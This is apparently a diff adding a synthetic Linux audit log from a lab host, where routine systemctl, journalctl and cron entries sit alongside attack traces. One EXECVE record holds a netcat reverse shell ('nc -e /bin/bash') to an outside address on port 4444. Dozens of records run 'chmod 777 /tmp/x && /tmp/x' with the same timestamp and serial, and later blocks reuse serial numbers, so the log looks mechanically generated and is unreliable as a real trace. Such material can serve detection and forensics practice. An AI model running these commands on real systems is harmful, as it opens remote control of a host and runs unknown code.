@@ -1,0 +1,402 @@
+type=SYSCALL msg=audit(1711755601.101:88): arch=c000003e syscall=59 success=yes exe="/usr/bin/bash" hostname=lab-host
+type=USER_CMD msg=audit(1711755601.405:90): pid=1441 uid=1000 auid=1000 cmd=systemctl status nginx
+type=EXECVE msg=audit(1711755602.101:89): argc=3 a0="/bin/bash" a1="-c" a2="nc -e /bin/bash 203.0.113.44 4444"
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=SERVICE_START msg=audit(1711755902.101:210): unit=cron.service result=success hostname=lab-host
+type=USER_CMD msg=audit(1711960701.101:211): pid=2230 uid=1000 auid=1000 cmd=systemctl status sshd
+type=SERVICE_START msg=audit(1711960711.101:212): unit=cron.service result=success hostname=lab-host
+type=USER_CMD msg=audit(1711960721.101:213): pid=2231 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=USER_CMD msg=audit(1777367713.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367713.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367715.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367715.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367717.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367717.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367719.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367719.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367721.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367721.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367723.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367723.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367725.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367725.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367727.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367727.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367729.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367729.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367731.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367731.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367733.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367733.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367735.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367735.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367738.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367738.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367740.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367740.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367742.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367742.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367744.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367744.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367746.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367746.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367748.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367748.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367750.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367750.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367752.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367752.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367754.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367754.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367756.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367756.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367758.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367758.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367760.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367760.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367762.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367762.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367764.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367764.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367766.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367766.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367768.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367768.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367770.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367770.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367772.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367772.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367774.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367774.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367776.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367776.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367778.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367778.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367780.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367780.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367783.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367783.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367785.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367785.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367787.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367787.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367789.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367789.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367791.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367791.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367793.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367793.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367795.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367795.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367797.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367797.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367799.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367799.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367801.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367801.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367803.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367803.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367805.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367805.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367807.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367807.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367809.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367809.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367811.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367811.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367813.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367813.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367815.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367815.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367817.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367817.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367819.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367819.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367821.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367821.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367823.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367823.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367826.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367826.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367828.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367828.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367830.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367830.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367832.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367832.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367835.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367835.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367837.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367837.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367839.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367839.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367841.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367841.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367843.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367843.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367845.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367845.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367847.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367847.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367849.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367849.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367851.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367851.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367853.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367853.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367855.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367855.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367857.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367857.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367859.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367859.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367861.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367861.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367864.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367864.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367866.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367866.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367868.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367868.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367870.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367870.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367872.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367872.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367874.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367874.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367876.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367876.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367878.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367878.102:211): unit=cron.service result=success hostname=lab-host
+type=EXECVE msg=audit(1711755802.101:190): argc=3 a0="/bin/bash" a1="-c" a2="chmod 777 /tmp/x && /tmp/x"
+type=USER_CMD msg=audit(1777367880.101:210): pid=2202 uid=1000 auid=1000 cmd=journalctl -u ssh.service -n 20
+type=SERVICE_START msg=audit(1777367880.102:211): unit=cron.service result=success hostname=lab-host
